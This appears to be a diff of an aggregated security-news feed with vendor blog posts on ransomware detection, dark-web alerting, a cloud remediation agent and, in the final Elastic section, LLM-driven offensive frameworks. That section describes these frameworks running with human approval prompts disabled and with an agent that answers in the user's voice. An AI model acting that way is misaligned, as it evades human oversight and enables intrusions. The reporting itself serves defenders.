+> Recorded Future’s Insikt Group, in its H1 2026 malware and vulnerability trends analysis, found that threat actors also abuse developer tools, exposed software, and trusted...
+
+Anticipating ransomware before encryption can come down to getting the right alert at the right time, even on infrastructure you may not know you own. This was the case for one Recorded Future customer.
+
+It started as one alert among the countless alerts a SOC handles each day: likely data exfiltration from a subsidiary to a Cobalt Strike C2 server associated with ransomware groups. The security team triaged it immediately and cut off exfiltration to cloud storage. That early detection prevented a potential encryption event. When the organization later appeared on a ransomware group’s leak site, the team knew the extortion claim traced back to an incident they had already contained.
+
+The alert came from Recorded Future Malicious Traffic Analysis (MTA), rooted in the comprehensiveness of the Intelligence Graph®. It tied the C2 to ransomware activity and identified subsidiary-owned infrastructure, giving the team a wider exposure net to catch the attack before encryption.
+
+That single event highlighted the importance of advanced detection with MTA, a feature of Recorded Future’s Cyber Operations solution. It also highlighted the importance of closing the attribution gap when an alert triggered for the brand name on a ransomware extortion site, a feature of Recorded Future’s Digital Risk Protection (DRP).
+
+When paired together, these two key solutions within the Recorded Future Platform provide robust intelligence to close the loop on security incidents and mitigate future attacks from the threat actors most likely to target your organization.
+
+Credential theft and data exposure
+
+Ransomware affiliates often walk in the front door, using stolen credentials obtained from infostealer malware on accounts without multi-factor authentication. Those credentials come from somewhere: infostealer logs, breach dumps, or exposed code on a public code repository.
+
+Recorded Future’s Insikt Group, in its H1 2026 malware and vulnerability trends analysis, found that threat actors also abuse developer tools, exposed software, and trusted workflows to steal credentials and blend into normal activity.
+
+The identity monitoring use case in DRP helps organizations get ahead of these threats by providing early notification when compromised credentials, browser session cookies, or infostealer logs are identified, with the ability to immediately enforce password resets to mitigate risk.
+
+With the code repository monitoring use case, Recorded Future commonly identifies published access keys and API tokens as well as leaked credentials. In the age of AI, it’s noteworthy that in many cases, the leaked information isn’t even published by humans. A 2025 study conducted by Anthropic covering 128,000 public repositories detected coding-agent activity in an estimated 16-23% of projects as of the end of October 2025.
+
+In fact, a Recorded Future customer recently confirmed this exact threat, stating that code repository monitoring had “surfaced internal data leakage tied to ungoverned AI (vibe-coding) usage.”
+
+Organizing dark web pre-attack signals
+
+Sometimes pre-attack signals aren’t as easy to identify as a leaked access key or stolen credential. The dark web is especially noisy.
+
+Threat actors mention organizations on dark web forums in many ways, from naming a company directly to vaguely referencing the target organization in an advertisement for their products or services. Any reference that matches a monitored keyword generates a detection, and detections become alerts once they cross a configured risk threshold. The triage agent then reaches a verdict on these results, surfacing only the alerts worthy of an analyst's attention based on factors like intent and relevance. Each alert includes a verdict, immediate takeaways, and a response plan. Together, these solve two major problems for organizations drowning in alerts: prioritization and actionability.
+
+Let’s pretend we are looking for mentions of a company, Acme Inc., on the dark web. A simple mention could generate thousands of alerts, but context matters. The triage agent organizes these detections and provides an immediate verdict, reducing the need to search endlessly for an interpretation of a finding.
+
+Prioritization in action: Decoding initial access brokers
+
+The most difficult pre-attack signals to detect and prioritize are often the most valuable. In September, the Insikt Group reported on how initial access brokers (IABs) obtain access to compromised organizations and advertise it to ransomware affiliates on the dark web. These advertisements, which are often cryptic, are a perfect use case for AI Alert Filtering.
+
+IABs often vaguely reference their target organization by mentioning details such as its geography, revenue, number of employees, and other data that can be found on sites like ZoomInfo. In rare cases, they directly name their target victim to avoid early detection from threat researchers.
+
+This type of activity has historically been extremely difficult to detect. Now organizations can set up an alert rule and use the AI filter capability based on a specific set of criteria (see Figure 1).
+
+Figure 1: AI Alert filtering only surfaces IAB listings within defined parameters
+
 ### [The Help Desk Role and AI Button That Can Hijack Your ServiceNow Admin](https://www.varonis.com/blog/servicenow-low-privilege-session-hijacking)
 2026-11-30 · Varonis Blog · Varonis
 
@@ -75073,51 +74953,6 @@ The specific sandbox-escape technique demonstrated in this post is fixed, and te
 For CISOs and ServiceNow teams, the real exposure isn't one vulnerability to patch. It's the assumption that low-privilege roles carry low risk in nearly every platform in your tech stack. In ServiceNow, any role that can write executable script into a template field or a Now Assist quick action deserves the same scrutiny as administrative access, because in practice it can produce the same outcome.
 
 Varonis is sharing this research so that security teams can stay secure and prevent incidents before they occur. If your organization runs ServiceNow, this is a good moment to revisit who holds these roles and how that access is monitored. Varonis customers get visibility into this kind of session and privilege abuse, and our team is available to help any organization assess where they stand.
-
-### [When Digital Risk Becomes Organizational Risk: Connecting Brand and Network Intelligence](https://www.recordedfuture.com/blog/digital-organizational-risk)
-2026-11-30 · Recorded Future · Recorded Future
-
-> Recorded Future’s Insikt Group, in its H1 2026 malware and vulnerability trends analysis, found that threat actors also abuse developer tools, exposed software, and trusted...
-
-Anticipating ransomware before encryption can come down to getting the right alert at the right time, even on infrastructure you may not know you own. This was the case for one Recorded Future customer.
-
-It started as one alert among the countless alerts a SOC handles each day: likely data exfiltration from a subsidiary to a Cobalt Strike C2 server associated with ransomware groups. The security team triaged it immediately and cut off exfiltration to cloud storage. That early detection prevented a potential encryption event. When the organization later appeared on a ransomware group’s leak site, the team knew the extortion claim traced back to an incident they had already contained.
-
-The alert came from Recorded Future Malicious Traffic Analysis (MTA), rooted in the comprehensiveness of the Intelligence Graph®. It tied the C2 to ransomware activity and identified subsidiary-owned infrastructure, giving the team a wider exposure net to catch the attack before encryption.
-
-That single event highlighted the importance of advanced detection with MTA, a feature of Recorded Future’s Cyber Operations solution. It also highlighted the importance of closing the attribution gap when an alert triggered for the brand name on a ransomware extortion site, a feature of Recorded Future’s Digital Risk Protection (DRP).
-
-When paired together, these two key solutions within the Recorded Future Platform provide robust intelligence to close the loop on security incidents and mitigate future attacks from the threat actors most likely to target your organization.
-
-Credential theft and data exposure
-
-Ransomware affiliates often walk in the front door, using stolen credentials obtained from infostealer malware on accounts without multi-factor authentication. Those credentials come from somewhere: infostealer logs, breach dumps, or exposed code on a public code repository.
-
-Recorded Future’s Insikt Group, in its H1 2026 malware and vulnerability trends analysis, found that threat actors also abuse developer tools, exposed software, and trusted workflows to steal credentials and blend into normal activity.
-
-The identity monitoring use case in DRP helps organizations get ahead of these threats by providing early notification when compromised credentials, browser session cookies, or infostealer logs are identified, with the ability to immediately enforce password resets to mitigate risk.
-
-With the code repository monitoring use case, Recorded Future commonly identifies published access keys and API tokens as well as leaked credentials. In the age of AI, it’s noteworthy that in many cases, the leaked information isn’t even published by humans. A 2025 study conducted by Anthropic covering 128,000 public repositories detected coding-agent activity in an estimated 16-23% of projects as of the end of October 2025.
-
-In fact, a Recorded Future customer recently confirmed this exact threat, stating that code repository monitoring had “surfaced internal data leakage tied to ungoverned AI (vibe-coding) usage.”
-
-Organizing dark web pre-attack signals
-
-Sometimes pre-attack signals aren’t as easy to identify as a leaked access key or stolen credential. The dark web is especially noisy.
-
-Threat actors mention organizations on dark web forums in many ways, from naming a company directly to vaguely referencing the target organization in an advertisement for their products or services. Any reference that matches a monitored keyword generates a detection, and detections become alerts once they cross a configured risk threshold. The triage agent then reaches a verdict on these results, surfacing only the alerts worthy of an analyst's attention based on factors like intent and relevance. Each alert includes a verdict, immediate takeaways, and a response plan. Together, these solve two major problems for organizations drowning in alerts: prioritization and actionability.
-
-Let’s pretend we are looking for mentions of a company, Acme Inc., on the dark web. A simple mention could generate thousands of alerts, but context matters. The triage agent organizes these detections and provides an immediate verdict, reducing the need to search endlessly for an interpretation of a finding.
-
-Prioritization in action: Decoding initial access brokers
-
-The most difficult pre-attack signals to detect and prioritize are often the most valuable. In September, the Insikt Group reported on how initial access brokers (IABs) obtain access to compromised organizations and advertise it to ransomware affiliates on the dark web. These advertisements, which are often cryptic, are a perfect use case for AI Alert Filtering.
-
-IABs often vaguely reference their target organization by mentioning details such as its geography, revenue, number of employees, and other data that can be found on sites like ZoomInfo. In rare cases, they directly name their target victim to avoid early detection from threat researchers.
-
-This type of activity has historically been extremely difficult to detect. Now organizations can set up an alert rule and use the AI filter capability based on a specific set of criteria (see Figure 1).
-
-Figure 1: AI Alert filtering only surfaces IAB listings within defined parameters
 
 ### [ARTEX Attacks: Why Behavioral Security Matters in the AI Era](https://www.darktrace.com/blog/artex-shows-why-behavioral-security-matters-in-the-ai-era)
 2026-11-29 · Darktrace Blog · Darktrace
@@ -82406,9 +82241,6 @@ The toolset also included a clipboard hijacker that swapped copied cryptocurrenc
 
 An operational security mistake also left the actor's file server publicly reachable, Talos said, giving researchers a view of its toolset and C2 settings.
 
-### [KPMG Canada Confirms Cyberattack as Hackers Access Confidential Client Tax Documents](https://news.google.com/rss/articles/CBMicEFVX3lxTE1RN2c4MEtwUkxrT2pZSFhQeFd2cHRWSklRRWN1SFJMb1pqX3pLa1VDWVh4Z1luWklEZHdWYkpsYmZxbm9aTTNQTlgtNmR2Y1hZWkNXMTdSc0NVdE50cG0xYTFpOXJoM05POV8tTnJyVTHSAXZBVV95cUxNREFNMWNtdnZXcWZBOF9BbUVacmVsUkxCTkZScUR3NjlXbWNwQlJLOHg1Vi1hWnFBeXpHdVE0NXhLcDVtUk1OY18xbS1ETG42aEdBVkRPYmNRQnBjNVM2QW9qYWpWS2lvOVBkYk5ZY3kyMnFkSE9B?oc=5)
-2026-11-20 · Google News: KPMG · KPMG
-
 ### [AI Joins the Industrial Attack Workflow](https://www.recordedfuture.com/blog/ai-industrial-attack-workflow)
 2026-11-20 · Recorded Future · Recorded Future
 
@@ -83682,6 +83514,9 @@ Many aren’t. They’re more likely to contain insecure services/apps, pre-inst
 2026-11-19 · Google News: KPMG · KPMG
 
 ### [KPMG Canada confirms confidential client tax documents accessed in cybersecurity breach](https://news.google.com/rss/articles/CBMijgFBVV95cUxPU1Yyc1M3ZVZkWG1wQjEtZ3lXSnN6VDRZcXZoTEpBYXUyMTRNbmdJaHpQVDA3bDVzdzZDMnJCTmJqbjlaOU56TUttMUs0RnlneUl2TW9vOUxJYTdFS3FYUkxzbFZFcXE5b3MzdmhtamIzTURGT1FlcTlCckY3cTRBQWtQMzB5Z1FkV21lRUd3?oc=5)
+2026-11-19 · Google News: KPMG · KPMG
+
+### [KPMG Canada Says Client Tax Records Accessed in Cybersecurity Breach](https://news.google.com/rss/articles/CBMikgFBVV95cUxNUlN3eGJPeVg4N3MwN0k0QTkzNmd1TDd2R2xneERvU0w4YTlXQWxZaUVFVmhCMnNHZGE5YnBuTU41a0VfZ3dOYmxMV2hYdXNFakFJZXR3Vl9yOE5VR0FGTTRIdTNSTEdkdm9oWnloYjJTTlRodmIzdFROYnJUbEx0NjlzekdENmw5cDgtc3k5cVdTQQ?oc=5)
 2026-11-19 · Google News: KPMG · KPMG
 
 ### [RMM Alerts at 2 AM: An MSP and SOC Incident Response Story](https://www.huntress.com/blog/rmm-alerts-msp-soc-incident-response)
@@ -85845,14 +85680,14 @@ Amy Ciminnisi 33:11
 
 Listeners, thanks for tuning in. I will put both of Chetan's blogs in the show notes below. We will have a brand new episode for you in another two weeks. In the meantime, you can check out Beers with Talos or subscribe to our Threat Source newsletter, which comes out every Thursday. And until then, stay safe out there.
 
+### [How NWN Is Becoming ‘The Place To Go For Cybersecurity’ In The AI Threat Landscape: Execs](https://news.google.com/rss/articles/CBMiwwFBVV95cUxNcXJiS1llR0l6cjk3N21GSlNocXk3eFZXc1dQZjNTR0ZYcWNaN21NN1U3ZHpfMzVwTzRqN2VnNjdMdnRiZWRJSTh5ZE9ZVTdZLW5xTngwalZZTnFyV2NjZHpCX29WMDJqbmtrblNuZ0VHNHkxOHVnY1A0QTJjT0swMWFhVzgtel9hcTZBaUQtaWk1WlJwNGlIMHRaeVZwSGROQVhSdVdFNDJlT3RvRE1xaTNTZm5XY253MjVOWFc1SlcxS0E?oc=5)
+2026-11-18 · Google News: Optiv · Optiv
+
 ### [Hackers Abuse Microsoft 365 Outage Confusion to Launch Fake Email Restoration Scams](https://news.google.com/rss/articles/CBMiVkFVX3lxTE42cFlXb1pqTmlyMnpwYjQtYkt0VjNtVkp4M1FvTjlQVUJFZVVPWE80UGtGNW5fU2dHNnFaTFZwVlpiejhRYkJvaGVLWXlLcG9yS2ppOXd30gFbQVVfeXFMTk5NcmdrRnlqMEhxMlJXbEw5TkxFRnh1cFBBamFLWGlsbGFnY1dfdTdRQ0NjZG9HMUZzRlQxNWw3ek1PdDNIWjNYRGJ4c25JbTJFME9NQWIybWw1NA?oc=5)
 2026-11-18 · Google News: Trellix · Trellix
 
 ### [Hackers Impersonate Microsoft Exchange Online Alerts to Trick Users During Microsoft 365 Outage](https://news.google.com/rss/articles/CBMieEFVX3lxTE1sd0trNFZoblNYT1hiblgwR2FNM2NOa05PSDc2MFJBUWxYbHJVU0g2T01OczRDdVctTzFVc3c2cVdydlhyZFY2enQydDM4Q0htMkhoQjBfdEpTTmpmc3lhQm9ZNmlMd18tQ2UxOEE0RmxDYVgtTURsM9IBfkFVX3lxTFBxMHJqX1R2b0JhUDdhcGMwTTFCa3RsR05fczZkWVhlNzBsR1Y5MnNZdGhhZXk5NHdrRzRzcGl4cVAyM2dJNGxNOXdTTUtjTFJPZkFlLW41NmY3QWl0Zkk3Z1V2VTlCdG1pQWRUYXdFV0ZkSWl4LUIwM3pHc3lQZw?oc=5)
 2026-11-18 · Google News: Trellix · Trellix
-
-### [How NWN Is Becoming ‘The Place To Go For Cybersecurity’ In The AI Threat Landscape: Execs](https://news.google.com/rss/articles/CBMiwwFBVV95cUxNcXJiS1llR0l6cjk3N21GSlNocXk3eFZXc1dQZjNTR0ZYcWNaN21NN1U3ZHpfMzVwTzRqN2VnNjdMdnRiZWRJSTh5ZE9ZVTdZLW5xTngwalZZTnFyV2NjZHpCX29WMDJqbmtrblNuZ0VHNHkxOHVnY1A0QTJjT0swMWFhVzgtel9hcTZBaUQtaWk1WlJwNGlIMHRaeVZwSGROQVhSdVdFNDJlT3RvRE1xaTNTZm5XY253MjVOWFc1SlcxS0E?oc=5)
-2026-11-18 · Google News: Optiv · Optiv
 
 ### [Hackers Abuse FortiGate and SonicWall VPN Access to Infiltrate Enterprise Networks](https://news.google.com/rss/articles/CBMiWEFVX3lxTFBUanlzVUg4dWx1Yy00UlhqdHN2SWI2MnkzaFJmS3R5X25HSGJyenZYTWx4WFY2T01ZVUk4T0lwVlUyd1BJeUdkWW1MTG9CZzFQdmUyRXpOMTbSAV5BVV95cUxNQmEwZTY1eHpUMWluQ0lBY3lERENjUEhDdktPU01UNnNEUGVUWnVlWUNYUDVjOG9TbmdKRnJHX3hKTGFtbTY2TEJQWHQwU1ZvMzFXR05kdkVVaS04dGJR?oc=5)
 2026-11-18 · Google News: SonicWall · Fortinet
@@ -88793,6 +88628,25 @@ GitHub repositories
 
 hxxps://github[.]com/LatonyCharnleyaW hxxps://github[.]com/StevenDFournier hxxps://github[.]com/VenoraKlanimU hxxps://github[.]com/JeneLeo hxxps://github[.]com/AlexandaJazzmynwC hxxps://github[.]com/FloraineSuvitC hxxps://github[.]com/bvgarciajocelynxccZ hxxps://github[.]com/Eclemensadolph1n hxxps://github[.]com/aYulysseserinYtas
 
+### [What Is Threat Intelligence Worth? 142 Security Teams Did the Math.](https://www.recordedfuture.com/blog/threat-intelligence-roi)
+2026-11-17 · Recorded Future · Recorded Future
+
+> Visibility comes first: 75% found risks they didn't know they had Security teams can't act on what they can't see
+
+Your board doesn't ask how many alerts your team closed. It wants to know what your security investments are worth in terms it already uses: revenue protected, losses avoided, and costs reduced.
+
+That question is hard to answer when attacks are faster and cheaper to scale, the attack surface reaches well past the perimeter, and teams are expected to do more without more headcount. We wanted real numbers on the value Recorded Future customers have experienced, so we partnered with UserEvidence to publish our 2027 ROI Report. It was built from a survey that asked 142 Recorded Future customers about the returns they're seeing.
+
+The average result is a 468% annual ROI.*
+
+Here's a first look at how they get there.
+
+Visibility comes first: 75% found risks they didn't know they had
+
+Security teams can't act on what they can't see. Many of the biggest blind spots sit outside the corporate network, where typosquatted domains, leaked credentials, and vendor exposure never trigger an internal alert.
+
+Of the customers surveyed, 75% gained visibility into previously unknown risks, the most commonly reported outcome. Among those who gained new visibility, 72% identified lookalike domains before they were weaponized, and 67% caught compromised credentials circulating on dark web markets. For Citizens Financial Group, that outside-in view of exposed credentials means a smaller attack surface and fewer openings for attackers:
+
 ### [Meet TheMailer: The AI Phishing Kit that Rewrites Emails and Taps Top Models](https://www.varonis.com/blog/themailer-ai-phishing-kit)
 2026-11-17 · Varonis Blog · Varonis
 
@@ -88903,25 +88757,6 @@ Email authentication helps here. Enforce SPF, DKIM, and DMARC at p=reject; monit
 Phishing training should also reflect how these emails look now. Bad grammar isn’t a reliable sign anymore, so teach users to be wary of urgency, unexpected requests, and login prompts, especially “unusual activity” or account statement alerts. Least-privilege access and data monitoring limit the damage if someone clicks anyway.
 
 Varonis Interceptor uses AI to analyze intent, context, and sender behavior, so it can stop phishing, BEC, and AI-generated lures that traditional email security misses. Book a quick demo to see how it works.
-
-### [What Is Threat Intelligence Worth? 142 Security Teams Did the Math.](https://www.recordedfuture.com/blog/threat-intelligence-roi)
-2026-11-17 · Recorded Future · Recorded Future
-
-> Visibility comes first: 75% found risks they didn't know they had Security teams can't act on what they can't see
-
-Your board doesn't ask how many alerts your team closed. It wants to know what your security investments are worth in terms it already uses: revenue protected, losses avoided, and costs reduced.
-
-That question is hard to answer when attacks are faster and cheaper to scale, the attack surface reaches well past the perimeter, and teams are expected to do more without more headcount. We wanted real numbers on the value Recorded Future customers have experienced, so we partnered with UserEvidence to publish our 2027 ROI Report. It was built from a survey that asked 142 Recorded Future customers about the returns they're seeing.
-
-The average result is a 468% annual ROI.*
-
-Here's a first look at how they get there.
-
-Visibility comes first: 75% found risks they didn't know they had
-
-Security teams can't act on what they can't see. Many of the biggest blind spots sit outside the corporate network, where typosquatted domains, leaked credentials, and vendor exposure never trigger an internal alert.
-
-Of the customers surveyed, 75% gained visibility into previously unknown risks, the most commonly reported outcome. Among those who gained new visibility, 72% identified lookalike domains before they were weaponized, and 67% caught compromised credentials circulating on dark web markets. For Citizens Financial Group, that outside-in view of exposed credentials means a smaller attack surface and fewer openings for attackers:
 
 ### [QUIC and Covert: Novel HTTP/3-Powered RATs Target Southeast Asian Governments](https://unit42.paloaltonetworks.com/custom-rats-target-southeast-asia-governments/)
 2026-11-16 · Palo Alto Unit 42 · Palo Alto Networks
@@ -90914,6 +90749,9 @@ Show notes
 
 Risky Bulletin: Hackers accessed Barracuda's cloud
 
+### [Leader of Qilin, the world's most active ransomware group, unmasked](https://news.google.com/rss/articles/CBMitwFBVV95cUxQOUtYWUN3cE5JZVU0WXFuVjNXSmpSbWdjcGxOUzYySEVsMHQ2SVZUWVcwZ1JNYkxnbFNUaV9OQWVjbi01bTliRV9Xd1BTREk4N3g2SUU5V2RfTm1ha2hlN2RjcUx0YldTTTVwYlVpUll5MmpYUWlaUXEtSkU1blpvc2ZkSzdvOXJOYldqeFExd3drWGN1bWxPTmgwb0FWOG93Ull5S1RkQVBOY1VVT2xDXzZnZkFKRkE?oc=5)
+2026-11-14 · Google News: NCC Group · NCC Group
+
 ### [Attackers use Crypto Exchange Names to Disguise Unauthorized Sessions on 100+ ScreenConnect Servers](https://www.huntress.com/blog/fake-crypto-exchange-sessions-screenconnect)
 2026-11-14 · Huntress Blog · Huntress
 
@@ -91238,1359 +91076,6 @@ IOCs
 
 IOCs related to these threats are available in our GitHub repository here.
 
-### [The Green Agent POV: Formulating the Fix for an Exposed Container with Sensitive Data Access](https://www.wiz.io/blog/inside-green-agent-investigation)
-2026-11-13 · Wiz Blog · Wiz
-
-> A critical Issue was just discovered in an environment: an internet-facing container running an image with a known initial-access vulnerability, with a role attached that can...
-
-A critical Issue was just discovered in an environment: an internet-facing container running an image with a known initial-access vulnerability, with a role attached that can reach sensitive data.
-
-With AI speed reducing the time from discovery to exploitation, the pressure to fix it fast is intense. Yet remediation is never just about speed. Teams are forced to balance security urgency with business continuity, racing against the clock to answer three critical questions: what’s impacted, what the fix is, and who to send that fix to.
-
-The Wiz Security Graph helps security teams answer the first question. It lays out the exact exposure path including the exposed endpoints, the deployment behind them, the image where the CVE sits, and the lateral movement path that carries an attacker from code execution to buckets holding PII.
-
-Finding the fix and the owner, however, requires deeper investigation that security teams can’t spend hours on. They must rapidly contact the developer to deploy a fix, if it even exists, and apply mitigations in the meanwhile without disrupting production uptime.
-
-That’s what we built Green Agent for. In this post, we’re excited to pull back the curtain and share how Green Agent investigates this exact Issue in minutes and determines the remediation strategies it recommends.
-
-The Investigation
-
-1. Understanding the Issue
-
-Green Agent started by ingesting the Security Graph context to map the full attack path. This Issue represented a toxic combination centered on a single Kubernetes deployment in an AWS EKS cluster.
-
-The Security Graph correlated five distinct risk types converging on this single workload:
-
-External Exposure: A direct network path from the internet to the container.
-
-Vulnerability: A known initial-access CVE-2026-111497 on the container image.
-
-Insecure Kubernetes Cluster: A pod mounting a service account token to bridge into the cloud.
-
-Unprotected Principal: An IAM role granting the workload access to cloud storage.
-
-Unprotected data: Sensitive customer records residing in those accessible buckets.
-
-Five risk types meant five distinct places where the attack chain could be broken - whether by removing the public exposure, patching the container image, unmounting the service account token, scoping down the IAM role, or purging the sensitive data.
-
-Before it could recommend how to break the chain without disrupting production uptime, Green Agent needed to validate the ground truth behind each risk factor. It began investigating the attack path step-by-step, starting at the perimeter.
-
-2. Validating Exposure: Is the Front Door Really Open?
-
-Before recommending a fix, Green Agent needed to determine whether network containment was even an option. Many cloud workloads appear public in configuration tables but are actually shielded behind internal subnets, VPNs, or closed security groups.
-
-Green Agent traced the full inbound route from 0.0.0.0/0:
-
-The Ingress Route: Traffic flowed from the public internet through an AWS Internet Gateway, routed across an AWS Network Load Balancer, passed through the Traefik Ingress controller, and directly into the application's main container.
-
-Unauthenticated Access: Both HTTP (port 80) and HTTPS (port 443) served public endpoints returning unauthenticated 2XX status codes.
-
-No Perimeter Defense: Green Agent inspected the hops and confirmed no Web Application Firewall (WAF) or firewall rules were in place.
-
-This established a critical operational boundary for remediation. Because this frontend was an intentionally public production service, simply pulling the network plug - like tearing down ingress or blocking the load balancer - would cause a total production outage. Any network-level remediation plan from Green Agent would need to preserve uptime, such as introducing authentication middleware rather than severing traffic entirely.
-
-3. Assessing Exploitability: Is the Vulnerability Running in Memory?
-
-With the front door confirmed open, Green Agent moved to the next link in the attack chain: the vulnerability risk factor, to evaluate whether the attack path could be severed at the application layer.
-
-It investigated the container image flaw: CVE-2026-111497 ("Broccoli2Shell"), a critical RCE in the Brotli decoder bundled with Node.js and cataloged in CISA’s Known Exploited Vulnerabilities (KEV).
-
-It confirmed from the Wiz Sensor that the vulnerable Brotli libraries were actively loaded in memory by the running Node.js process, verifying that code execution was a live, viable threat.
-
-Green Agent also checked upstream advisories and verified that vendor patches (including Node.js 22.23.4 and libbrotli 1.2.1) were already available, confirming a permanent code fix was viable.
-
-However, organizational release processes mean that rolling out a new container image through testing and CI/CD pipelines takes time. Because the attack path can be broken at any of the five risk types, Green Agent turned to the remaining links - the Kubernetes configuration, IAM role, and sensitive data - to see if the toxic combination could be severed immediately in the cloud.
-
-4. Evaluating Cloud Identity & Data: Can the Cloud Path be Severed?
-
-Investigating the workload's connection to cloud storage, Green Agent evaluated the three remaining risk types:
-
-The Cluster Remediation Lever (IRSA): Green Agent examined the Kubernetes service account and confirmed it projected cloud credentials via IRSA into the container. This revealed an immediate mitigation lever: disabling token automount on the pod spec to cut off cloud access.
-
-The IAM Remediation Lever: Inspecting the assumed IAM role, Green Agent found overprivileged s3:GetObject and wildcard s3:* permissions across three S3 buckets. This surfaced a second lever: scoping the IAM policy down to least privilege.
-
-The Data Remediation Lever: Querying the S3 buckets revealed over 5,000 unmasked records (credit cards and PII) in files, identifying a third remediation lever: purging or masking unprotected data at rest.
-
-Investigating these layers proved that Green Agent didn't have to wait on a code deployment to neutralize the risk. Multiple zero-downtime levers were available in the cloud right now.
-
-5. Code-to-Cloud Lineage: Finding the Source and Owners
-
-Cloud mitigations can sever the attack path immediately and buy critical time, but permanent remediation requires fixing at the source. If changes aren't committed to code, the next CI/CD build or Terraform apply will simply overwrite your cloud tweaks and recreate the issue. Green Agent called its Code Subagent to bridge the runtime assets back to version control, tracing the container image to its source Dockerfile, the overprivileged IAM role to its Terraform definitions, and the workload to its GitOps deployment manifests.
-
-By inspecting commit history and metadata, Green Agent connected each fix directly to the engineers who actually maintain the code: the application developer, service owner, and infrastructure lead so security teams didn’t have to go on a search for the right owner.
-
-6. Determining a Verdict and Creating Remediation Plans
-
-Within minutes, Green Agent analyzed organizational context to reach a verdict that this Issue needed to be remediated and is of Critical severity. Green Agent factored in real business impact: the workload belonged to High Business Impact (HBI) production projects, formed an active breach path to 5,000+ sensitive records, and aligned with historical remediation evidence showing 100% of similar sampled issues in the subscription were successfully remediated with a 0% rejection rate.
-
-To break the toxic combination, Green Agent determined that Mitigate and Fix plans were most appropriate to break the risk types identified, balancing immediate protection against permanent resolution:
-
-Mitigate Plans: Immediate actions security teams can deploy right now to reduce the risk, like disabling service account token automount to instantly sever cloud access while developers work on the code fix.
-
-Fix Plans: Permanent root-cause resolutions, like updating the base image in the Dockerfile or scoping down Terraform IAM policies.
-
-Just as importantly, Green Agent evaluated operational trade-offs to skip unviable strategies: it explicitly rejected deleting the ingress because severing an intentionally public frontend would cause a total production outage, and skipped long-term hardening where environment prerequisites weren't in place.
-
-Finally, Green Agent turned planning into execution by assigning each plan directly to its verified owner, ready to resolve via a one-click pull request or by handing instructions straight to a coding agent.
-
-Why this Matters
-
-Green Agent brought two things to this remediation that are notoriously difficult to balance in security: addressing security urgency, and maintaining the context needed to protect business continuity.
-
-First, speed. With risks and threats moving faster than ever, security urgency demands an immediate response. A human team investigating this toxic combination would spend hours or days context-switching: security analysts verifying the public endpoint, platform engineers checking if the Brotli library is actually in memory, cloud admins auditing IAM policies, and developers tracking down which Git repository built the image. Green Agent conducted this investigation in minutes, eliminating the friction and guesswork that typically stalls remediation.
-
-Secondly, operational intelligence. Remediation isn’t only a security team problem, it’s an organizational decision that requires understanding real-world trade-offs. Green Agent knew better than to propose deleting the ingress and taking down a public service that would impact the business. Instead, it distinguished between immediate, zero-downtime cloud mitigations and permanent code fixes, found the exact files in version control, and assigned the work directly to the engineers who own them.
-
-That balance is how organizations can move towards autonomous remediation. Trust has to be earned before teams hand over the keys to auto-execution. That trust is built on context: when engineers see that an agent genuinely understands business trade-offs and won't break production, they can safely evolve from reviewing every action (human-in-the-loop) to supervisory oversight (human-on-the-loop).
-
-That progression is what finally enables teams to get on a path to self-healing, while giving engineers their time back to keep building.
-
-### [Inside the loop: Five AI attack frameworks that never ask permission](https://www.elastic.co/security-labs/threat-command/agentic-offensive-frameworks-detection-artex)
-2026-11-13 · Elastic Security Labs · Elastic Security
-
-> What agentic offensive frameworks change for detection and response Agentic attacks land effects in seconds Within a burst, an agentic loop issues steps seconds apart, and each...
-
-Five agentic offensive frameworks install with a single script or Compose file and have drawn more than 60,000 GitHub stars between them: ARTEX, CyberStrikeAI, Cairn, PentAGI, and HexStrike. All five have already turned up in intrusions rather than only in red team engagements. Google Threat Intelligence Group (GTIG) and Mandiant have observed ARTEX, Cairn, HexStrike, and PentAGI in incident response engagements, and Microsoft has attributed ARTEX use to Storm-0940. We traced an AI-assisted AWS intrusion to a CyberStrikeAI server in One CyberStrikeAI Server, Eight AWS Identities.
-
-An agentic offensive framework puts a large language model (LLM) in charge of the scanners, curl, shells, and cloud CLIs that red teams and threat actors already use. The tools are familiar, but the loop around them is new: a model plans each step, splits the work across agents, builds or installs what it lacks, and in ARTEX’s case moves on in bursts of two to 25 seconds. We read the source of all five, alongside the public incident reporting, to work out what reaches a defender’s telemetry when one of them runs. None of them enforces authorization in code, and every action they take still has to land in telemetry you already collect.
-
-Key takeaways
-
-Agentic frameworks such as ARTEX work in bursts of seconds, so the detections trusted to start containment have to be chosen before an incident begins.
-
-None of the five frameworks enforces authorization in code by default. Three assert it in the prompt, and the only target restrictions active by default are blocklists for government and education domains.
-
-The frameworks are loud by default and, in ARTEX and CyberStrikeAI, change route when blocked. They also change faster than signatures, but their actions do not. Every action that touches your environment reaches defenders as a process, a web request, an API call, or a sign-in, so detections anchored on behavior outlast those anchored on a source address, a User-Agent, or a framework's fingerprint.
-
-How agentic offensive frameworks differ from Traditional C2 Frameworks
-
-Cobalt Strike and Brute Ratel C4 put a human operator behind an implant, deciding what to run next. Agentic frameworks keep the tools and replace the operator's think time with a planning loop. GTIG observed ARTEX execution bursts of roughly two to 25 seconds, while NorForge, tracking exposed Cairn panels it assessed as malicious, found that one actor cluster's successful projects took just under 23 hours on average from start to goal. Individual bursts fit within a short detection window, but operations can run for hours, so connecting bursts into one operation requires a long lookback.
-
-The agents and most of the tooling usually run on infrastructure the attacker controls, calling a hosted or self-run model. What reaches your environment is what the tools do to it, recorded as new processes on your hosts, API calls in your cloud audit logs, and sign-ins.
-
-ARTEX, CyberStrikeAI, Cairn, PentAGI and HexStrike compared
-
-The five frameworks share the same loop but differ in where the model runs and what starts each tool.
-
-Autonomy is the default. CyberStrikeAI ships with approval mode off, PentAGI's Compose file sets ASK_USER to false, Cairn launches two of its three coding-agent worker types with their approval prompts disabled, and ARTEX runs its agents in a bypass permission mode, so none of the four waits for human approval by default.
-
-Beyond the shared loop, each framework makes a distinctive design choice.
-
-ARTEX pairs an event-driven planner with parallel workers and keeps the human to a chat agent that observes progress and steers by hints. Its bundled browser extension records an operator's authenticated session, with captchas and one-time codes solved once, and hands those requests to the agents as evidence. We reviewed a public English-translated copy of the original repository.
-
-CyberStrikeAI is a complete operator console. It builds its own implants, runs C2 listeners and a WebShell manager, and connects to chat platforms such as Telegram, Slack, Discord, and DingTalk.
-
-Cairn delegates the work to existing coding agents. Its workers are command-line tools running inside Kali containers, and its README describes its debut in an AI penetration testing competition.
-
-PentAGI keeps its agents moving with a reflector agent. When an agent hesitates or answers in prose instead of acting, the reflector replies in the user's voice, and the exchange is recorded as a human message.
-
